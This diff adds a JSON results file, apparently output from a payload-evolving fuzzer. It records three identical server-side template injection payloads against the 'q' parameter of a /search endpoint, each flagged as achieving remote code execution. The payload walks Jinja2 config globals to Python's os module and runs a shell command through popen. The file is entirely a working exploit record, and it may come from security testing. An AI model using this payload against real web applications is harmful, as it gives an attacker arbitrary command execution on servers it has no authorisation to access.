@@ -1,0 +1,38 @@
+[
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 0,
+    "discovery_time": 1775265048.7224262
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 0,
+    "discovery_time": 1775265049.373413
+  },
+  {
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "endpoint": "/search",
+    "param": "q",
+    "vuln_type": "ssti",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [],
+    "parent_payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "generation": 0,
+    "discovery_time": 1775265050.015612
+  }
+]
